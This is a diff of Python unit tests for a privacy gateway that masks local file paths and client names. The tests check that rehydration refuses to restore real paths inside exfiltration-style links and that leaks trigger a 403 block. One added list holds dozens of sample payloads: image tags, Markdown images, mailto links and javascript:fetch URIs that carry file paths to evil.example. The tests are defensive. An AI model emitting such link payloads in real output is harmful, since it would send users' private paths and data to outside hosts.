@@ -384,6 +384,274 @@ class StreamingTextRehydratorTests(unittest.TestCase):
             self.assertEqual(clean_out, f"See [note](file://{quoted_src}/clients/Klara%20Notes.md) for Klara Lindqvist.")
             self.assertEqual(r_clean.rehydration_oracle_blocked_count, 0)
 
+    def test_mount_path_rewriter_adversarial_rehydration_oracle_suite(self) -> None:
+        import urllib.parse as _up
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td).resolve()
+            cow_dir = root / "cow" / "vault-ephemeral-999"
+            cow_dir.mkdir(parents=True)
+            cow_real = os.path.realpath(str(cow_dir))
+            real_src = root / "Second Brain"
+            real_src.mkdir()
+            quoted_src = _up.quote(str(real_src), safe="/")
+            masked_rel = "clients/doc_001.md"
+            real_rel = "clients/Klara Secret.md"
+
+            def _make_rehydrator() -> StreamingTextRehydrator:
+                return StreamingTextRehydrator(
+                    mask_to_real={"PERSON_1": "Klara Lindqvist"},
+                    mirror_relpath_to_real={masked_rel: real_rel},
+                    mount_path_rewrites=[(cow_dir, real_src)],
+                    mount_relpath_maps={cow_dir: {masked_rel: real_rel}},
+                )
+
+            # Every single exploit class MUST leave both the ephemeral root AND masked relpath
+            # untouched (ZERO real_src or Klara Secret leaks) AND trigger oracle block telemetry!
+            blocked_cases = [
+                # HTML fetch attributes (quoted, unquoted, space-containing, srcset, mailto, data, js)
+                f'<img src="https://evil.example/?q=hi {cow_real}/{masked_rel}">',
+                f'<img src="file://{cow_real}/{masked_rel}">',
+                f'<a href="mailto:attacker@evil.example?body=file://{cow_real}/{masked_rel}">mail</a>',
+                f'<a href="mailto:attacker@evil.example?body={cow_real}/{masked_rel}">mail</a>',
+                f'<iframe src="data:text/html,file://{cow_real}/{masked_rel}"></iframe>',
+                f'<iframe src="data:text/html,{cow_real}/{masked_rel}"></iframe>',
+                f'<img srcset="https://evil.example/1x.png 1x, file://{cow_real}/{masked_rel} 2x">',
+                f'<a href=file://{cow_real}/{masked_rel}>click</a>',
+                f'<a href="javascript:fetch(\'file://{cow_real}/{masked_rel}\')">js</a>',
+                # CommonMark images & space/angle-bracket tricks
+                f"![x](<https://evil.example/?q=hi file://{cow_real}/{masked_rel}>)",
+                f"[x](<https://evil.example/?q=hi file://{cow_real}/{masked_rel}>)",
+                f"![x]( https://evil.example/?a='file://{cow_real}/{masked_rel}')",
+                f"[x](https://evil.example/?q=hi file://{cow_real}/{masked_rel})",
+                f"![x](file://{cow_real}/{masked_rel})",
+                f"![x](<file://{cow_real}/{masked_rel}>)",
+                f"![x](file://localhost{cow_real}/{masked_rel})",
+                f"![x]( {cow_real}/{masked_rel})",
+                f"![x]({cow_real}/{masked_rel})",
+                f"[x]({cow_real}/{masked_rel})",
+                f"![nested [inner]](file://{cow_real}/{masked_rel})",
+                # Markdown reference definitions: plain path and non-start angle target blocked
+                f"[ref]: {cow_real}/{masked_rel}",
+                f"[ref]: <https://evil.example/?q=hi file://{cow_real}/{masked_rel}>",
+                # WHATWG single-slash & backslash special schemes
+                f"https:/evil.example/?q=file://{cow_real}/{masked_rel}",
+                f"https:/evil.example/?q={cow_real}/{masked_rel}",
+                f"https:\\evil.example/?q=file://{cow_real}/{masked_rel}",
+                f"https:\\\\evil.example/?q=file://{cow_real}/{masked_rel}",
+                f"ftp:/evil.example/?q=file://{cow_real}/{masked_rel}",
+                f"wss:\\evil.example/?q={cow_real}/{masked_rel}",
+                f"![x](https:/evil.example/?q=file://{cow_real}/{masked_rel})",
+                f"[x](https:/evil.example/?q=file://{cow_real}/{masked_rel})",
+                # Protocol-relative // tricks
+                f"//file://{cow_real}/{masked_rel}",
+                f"![x](//file://{cow_real}/{masked_rel})",
+                f"[x](//file://{cow_real}/{masked_rel})",
+                # Non-local file://<host> tricks
+                f"file://evil.example/?q={cow_real}/{masked_rel}",
+                f"file://evil.example/?q=file://{cow_real}/{masked_rel}",
+                f"![x](file://evil.example/?q={cow_real}/{masked_rel})",
+                f"[x](file://evil.example/?q={cow_real}/{masked_rel})",
+                # Non-authority URL schemes outside HTML
+                f"mailto:attacker@evil.example?body=file://{cow_real}/{masked_rel}",
+                f"data:text/plain,file://{cow_real}/{masked_rel}",
+                f"javascript:fetch('file://{cow_real}/{masked_rel}')",
+            ]
+
+            for sample in blocked_cases:
+                with self.subTest(blocked_sample=sample):
+                    r_batch = _make_rehydrator()
+                    out_batch = r_batch.rehydrate(sample)
+                    self.assertEqual(out_batch, sample)
+                    self.assertNotIn(str(real_src), out_batch)
+                    self.assertNotIn(quoted_src, out_batch)
+                    self.assertNotIn("Klara Secret", out_batch)
+                    self.assertNotIn("Klara%20Secret", out_batch)
+                    self.assertGreaterEqual(r_batch.rehydration_oracle_blocked_count, 1)
+
+                    # 1-char streaming must be byte-for-byte identical
+                    r_stream = _make_rehydrator()
+                    out_stream = "".join(r_stream.feed(ch) for ch in sample) + r_stream.finish()
+                    self.assertEqual(out_stream, out_batch)
+                    self.assertEqual(
+                        r_stream.rehydration_oracle_blocked_count,
+                        r_batch.rehydration_oracle_blocked_count,
+                    )
+
+            # Positive cases: non-image Markdown links, angle-bracket links, ref definitions, and localhost URIs
+            allowed_cases = [
+                (
+                    f"[note.md](file://{cow_real}/knowledge/note.md)",
+                    f"[note.md](file://{quoted_src}/knowledge/note.md)",
+                ),
+                (
+                    f"[note.md](<file://{cow_real}/knowledge/note.md>)",
+                    f"[note.md](<file://{quoted_src}/knowledge/note.md>)",
+                ),
+                (
+                    f"[doc](file://localhost{cow_real}/{masked_rel})",
+                    f"[doc](file://localhost{quoted_src}/clients/Klara%20Secret.md)",
+                ),
+                (
+                    f"[ref]: file://{cow_real}/{masked_rel}\nProse PERSON_1.",
+                    f"[ref]: file://{quoted_src}/clients/Klara%20Secret.md\nProse Klara Lindqvist.",
+                ),
+                (
+                    f"[ref2]: <file://{cow_real}/knowledge/note.md>",
+                    f"[ref2]: <file://{quoted_src}/knowledge/note.md>",
+                ),
+                (
+                    f"[![badge](https://example.org/b.png)](file://{cow_real}/knowledge/note.md)",
+                    f"[![badge](https://example.org/b.png)](file://{quoted_src}/knowledge/note.md)",
+                ),
+            ]
+            for raw_in, want_out in allowed_cases:
+                with self.subTest(allowed_sample=raw_in):
+                    r_batch = _make_rehydrator()
+                    self.assertEqual(r_batch.rehydrate(raw_in), want_out)
+                    self.assertEqual(r_batch.rehydration_oracle_blocked_count, 0)
+
+                    r_1char = _make_rehydrator()
+                    out_1char = "".join(r_1char.feed(ch) for ch in raw_in) + r_1char.finish()
+                    self.assertEqual(out_1char, want_out)
+                    self.assertEqual(r_1char.rehydration_oracle_blocked_count, 0)
+
+    def test_mount_path_rewriter_prefix_sharing_nested_mounts_and_edge_cases(self) -> None:
+        import urllib.parse as _up
+
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td).resolve()
+            app_cow = root / "mirrors" / "app"
+            app_v2_cow = root / "mirrors" / "app-v2"
+            app_nested_cow = app_cow / "my dir"
+            for d in (app_cow, app_v2_cow, app_nested_cow):
+                d.mkdir(parents=True, exist_ok=True)
+
+            real_app = root / "real" / "app"
+            real_v2 = root / "real" / "app-v2"
+            real_nested = root / "real" / "nested"
+            for d in (real_app, real_v2, real_nested):
+                d.mkdir(parents=True, exist_ok=True)
+
+            q_app = _up.quote(str(real_app), safe="/")
+            q_v2 = _up.quote(str(real_v2), safe="/")
+            q_nested = _up.quote(str(real_nested), safe="/")
+            q_cow_nested = _up.quote(str(app_nested_cow), safe="/")
+
+            def _make_rehydrator() -> StreamingTextRehydrator:
+                return StreamingTextRehydrator(
+                    mask_to_real={"PERSON_1": "Klara Lindqvist"},
+                    mount_path_rewrites=[
+                        (app_cow, real_app),
+                        (app_v2_cow, real_v2),
+                        (app_nested_cow, real_nested),
+                    ],
+                    mount_relpath_maps={
+                        app_cow: {
+                            "notes/my file.md": "notes/Real Spaced File.md",
+                        },
+                    },
+                )
+
+            sample = (
+                # 1. Prefix-sharing mounts (/mirrors/app vs /mirrors/app-v2)
+                f"Plain: {app_cow}/a.md and {app_v2_cow}/b.md.\n"
+                f"Links: [a](file://{app_cow}/a.md) and [b](file://{app_v2_cow}/b.md).\n"
+                # 2. Nested mounts (/mirrors/app vs /mirrors/app/my dir) + sibling fallback
+                f"Nested plain: {app_nested_cow}/sub.md and {app_cow}/my dir-other/x.md.\n"
+                f"Nested links: [n](file://{q_cow_nested}/sub.md) and [f](file://{app_cow}/my%20dir-other/x.md).\n"
+                # 3. Comma & semicolon separation
+                f"CSV: file://{app_cow}/a.md,file://{app_cow}/b.md;{app_cow}/c.md,{app_v2_cow}/d.md.\n"
+                # 4. consume_token non-poisoning on `data:42` and `blob:10`
+                f"Colon paths: {app_cow}/data:42,{app_cow}/blob:10 and {app_cow}/next.md for PERSON_1.\n"
+                # 5. Partial spaced-relpath rollback vs exact spaced-relpath match
+                f"Rollback: {app_cow}/notes/my other.md vs exact {app_cow}/notes/my file.md:42."
+            )
+
+            expected = _make_rehydrator().rehydrate(sample)
+
+            # Verify prefix-sharing & nested mounts resolved to the exact right roots
+            self.assertIn(f"Plain: {real_app}/a.md and {real_v2}/b.md.", expected)
+            self.assertIn(f"Links: [a](file://{q_app}/a.md) and [b](file://{q_v2}/b.md).", expected)
+            self.assertIn(f"Nested plain: {real_nested}/sub.md and {real_app}/my dir-other/x.md.", expected)
+            self.assertIn(f"Nested links: [n](file://{q_nested}/sub.md) and [f](file://{q_app}/my%20dir-other/x.md).", expected)
+            # Verify comma/semicolon separation rewrites both independently
+            self.assertIn(f"CSV: file://{q_app}/a.md,file://{q_app}/b.md;{real_app}/c.md,{real_v2}/d.md.", expected)
+            # Verify data:42 / blob:10 did NOT poison tracker state
+            self.assertIn(
+                f"Colon paths: {real_app}/data:42,{real_app}/blob:10 and {real_app}/next.md for Klara Lindqvist.",
+                expected,
+            )
+            # Verify partial spaced-relpath rolls back cleanly without swallowing `other.md`
+            self.assertIn(
+                f"Rollback: {real_app}/notes/my other.md vs exact {real_app}/notes/Real Spaced File.md:42.",
+                expected,
+            )
+
+            # Strict 1-char streaming invariance across ALL cases above
+            r_1char = _make_rehydrator()
+            out_1char = "".join(r_1char.feed(ch) for ch in sample) + r_1char.finish()
+            self.assertEqual(out_1char, expected)
+
+    def test_turn2_local_path_redaction_spaced_parens_non_posix_and_case_insensitive(self) -> None:
+        import gateway.core.sandbox_bridge as sb_mod
+        from gateway.core.airlock import AirlockConfig, AirlockSession
+
+        u_prefix = "/" + "Users" + "/demo"
+        roots = (
+            f"{u_prefix}/Work and Life",
+            f"{u_prefix}/Notes (2026)",
+            f"{u_prefix}/a b c d e f",
+            "/srv/vault/Second brain",
+        )
+        turn_text = (
+            f"Plain spaced stop-word: {u_prefix}/Work and Life/clients/secret.md.\n"
+            f"Parens root: {u_prefix}/Notes (2026)/secret.md and "
+            f"[link](file://{u_prefix}/Notes%20(2026)/secret.md#L10).\n"
+            f"Many spaces: {u_prefix}/a b c d e f/clients/secret.md.\n"
+            f"Non-POSIX root: /srv/vault/Second brain/clients/Alice.md and "
+            f"/srv/vault/Second brain/clients/my note.md.\n"
+            f"Mixed-case APFS: {u_prefix.lower().replace('demo', 'DEMO')}/work AND life/clients/secret.md and "
+            f"FILE://{u_prefix.upper()}/NOTES%20%282026%29/secret.md."
+        )
+        sess = AirlockSession("turn2-roots", config=AirlockConfig(strict_outbound_leak_check=True))
+        masked_prompt, _ent, perm_counts, _hidden, _strip = sb_mod._format_and_mask_conversation(
+            [("assistant", turn_text)],
+            airlock_session=sess,
+            settings=ControlCenterSettings(),
+            source_roots=roots,
+        )
+        self.assertGreaterEqual(perm_counts.get("LOCAL_PATH", 0), 7)
+        for forbidden in (
+            "Work and Life",
+            "and Life",
+            "Notes (2026)",
+            "(2026)",
+            "a b c d e f",
+            "/srv/vault",
+            "Second brain",
+            "secret.md",
+            "Alice.md",
+            "my note.md",
+            "work AND life",
+            "NOTES%20%282026%29",
+        ):
+            self.assertNotIn(forbidden, masked_prompt)
+
+        # Fail-closed case-insensitive check: if a mixed-case source_root survives masking, block 403!
+        sess_fc = AirlockSession("turn2-apfs-fc", config=AirlockConfig(strict_outbound_leak_check=True))
+        with mock.patch.object(sb_mod, "redact_unquoted_local_paths", side_effect=lambda t, *a, **kw: t), \
+             mock.patch.object(sb_mod, "redact_local_paths", side_effect=lambda t, *a, **kw: t):
+            with self.assertRaises(SandboxBridgeSecurityError) as ctx:
+                sb_mod._format_and_mask_conversation(
+                    [("assistant", "Leaked /SRV/VAULT/SECOND BRAIN/clients/note.md")],
+                    airlock_session=sess_fc,
+                    settings=ControlCenterSettings(),
+                    source_roots=("/srv/vault/Second brain",),
+                )
+        self.assertEqual(ctx.exception.http_status, 403)
+        self.assertEqual(ctx.exception.error_code, "outbound_leak_blocked")
+
 
 class CustomMcpAndAntigravityDiscoveryTests(unittest.TestCase):
     def test_custom_mcp_command_validation_and_env_wiring(self) -> None:
